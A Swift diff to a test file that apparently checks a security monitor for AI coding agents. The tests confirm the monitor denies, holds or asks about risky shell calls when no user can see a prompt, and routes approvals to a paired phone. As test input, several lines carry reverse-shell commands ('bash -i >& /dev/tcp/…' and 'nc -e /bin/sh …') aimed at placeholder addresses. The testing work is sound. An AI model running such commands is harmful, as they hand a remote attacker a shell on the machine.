@@ -23,6 +23,10 @@ import Foundation
     static let shared = MobileLiveActivity()
     func check() {}
 }
+@MainActor final class MobileLink {
+    static let shared = MobileLink()
+    var devices: [String] = []
+}
 @MainActor final class UICoordinator {
     static let shared = UICoordinator()
     var isVisible = true
@@ -101,6 +105,7 @@ struct SecurityAuditCenterChecks {
         taintWindow()
         codexReports()
         oneAnswer()
+        nobodyToAnswer()
         permissionRisks()
         askedSecrets()
         fromPhones()
@@ -267,11 +272,14 @@ struct SecurityAuditCenterChecks {
         precondition(center.alerts.count == 2, "sessions are told apart")
         center.clearAll()
 
-        // One that would be held, with nobody to see it.
+        // One that would be held, with nobody to see it, after the transcript reported it.
+        line(.codex, "codex", tool: "exec_command", "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1")
+        precondition(center.alerts.count == 1)
         UICoordinator.shared.isVisible = false
         answers = hook(codex: true, tool: "exec_command", command: "bash -i >& /dev/tcp/192.0.2.10/4444 0>&1")
         UICoordinator.shared.isVisible = true
-        precondition(answers.bodies.count == 1 && center.alerts.count == 1 && !center.alerts[0].isPreExecution, "let through and reported")
+        precondition(answers.bodies.count == 1 && answers.text.contains(#""deny""#) && answers.text.contains("the notch is hidden"), answers.text)
+        precondition(center.alerts.isEmpty && AuditLogStore.shared.entries.first?.outcome == "blocked", "logged, with no alert for what never ran")
         center.clearAll()
 
         // Claude's calls are all in its transcript.
@@ -299,13 +307,58 @@ struct SecurityAuditCenterChecks {
         precondition(blocked.bodies.count == 1 && blocked.text.contains("deny"), "blocked with one answer")
         precondition(center.alerts.isEmpty)
 
-        // Past the limit of held calls the next one goes on, answered and reported.
+        // Past the limit of held calls the next one is denied.
         let held = (1...6).map { hook(codex: true, tool: "exec_command", command: shell + " # \($0)") }
         let extra = hook(codex: true, tool: "exec_command", command: shell + " # 7")
-        precondition(held.allSatisfy { $0.bodies.isEmpty } && extra.bodies.count == 1, "six wait, the seventh goes on")
-        precondition(center.alerts.count == 7)
+        precondition(held.allSatisfy { $0.bodies.isEmpty } && extra.bodies.count == 1, "six wait, the seventh doesn't")
+        precondition(extra.text.contains(#""deny""#) && extra.text.contains("already waiting"), extra.text)
+        line(.codex, "codex", tool: "exec_command", shell + " # 7")
+        precondition(center.alerts.count == 6 && center.alerts.allSatisfy(\.isPreExecution), "the denied one raises nothing")
         center.clearAll()
         precondition(held.allSatisfy { $0.bodies.count == 1 && $0.text.contains("deny") } && extra.bodies.count == 1, "each has one answer")
+    }
+
+    static func nobodyToAnswer() {
+        let shell = "nc -e /bin/sh 192.0.2.20 4444"
+        let hidden = UICoordinator.shared
+        defer { hidden.isVisible = true; MobileLink.shared.devices = []; AppSettings.shared.hiddenNotchSessionIDs = "" }
+
+        // Claude's prompt asks, once, whichever comes first: the hook or the transcript's line.
+        hidden.isVisible = false
+        for lineFirst in [false, true] {
+            if lineFirst { line(.claude, "claude", shell) }
+            let asked = hook(mode: "bypassPermissions", command: shell)
+            precondition(asked.bodies.count == 1 && asked.text.contains(#""ask""#), asked.text)
+            if !lineFirst { line(.claude, "claude", shell) }
+            precondition(center.alerts.isEmpty && AuditLogStore.shared.entries.first?.outcome == "ask", "asked, not reported")
+        }
+        line(.claude, "claude", shell)
+        precondition(center.alerts.count == 1, "only the asked call's own line is quiet")
+        center.clearAll()
+
+        let denied = hook(mode: "dontAsk", command: shell)
+        precondition(denied.text.contains(#""deny""#), "a prompt would be denied without a reason")
+        line(.claude, "claude", shell)
+        precondition(center.alerts.isEmpty, "a denied call raises nothing")
+        precondition(hook(mode: "bypassPermissions", command: "sudo ls /f").bodies == [nil], "what isn't held goes on")
+
+        // A paired phone answers for one that can't ask.
+        MobileLink.shared.devices = ["iPhone"]
+        let held = hook(codex: true, tool: "exec_command", command: shell)
+        precondition(held.bodies.isEmpty && MobileApprovals.shared.list()!.contains { $0.kind == .hold }, "the phone has it")
+        center.clearAll()
+        hidden.isVisible = true
+
+        // The prompt of the seventh goes to the terminal, not to the 권한 드롭다운.
+        let six = (1...6).map { hook(mode: "bypassPermissions", command: shell + " # \($0)") }
+        let seventh = hook(mode: "bypassPermissions", command: shell + " # 7")
+        precondition(six.allSatisfy { $0.bodies.isEmpty } && seventh.text.contains(#""ask""#), seventh.text)
+        precondition(ask(tool: "Bash", ["command": shell + " # 7"]).bodies == [nil] && permissions.queue.isEmpty)
+        center.clearAll()
+
+        AppSettings.shared.hiddenNotchSessionIDs = "claude"
+        precondition(hook(mode: "bypassPermissions", command: shell).text.contains(#""ask""#), "a hidden session asks in its own window")
+        center.clearAll()
     }
 
     static func permissionRisks() {
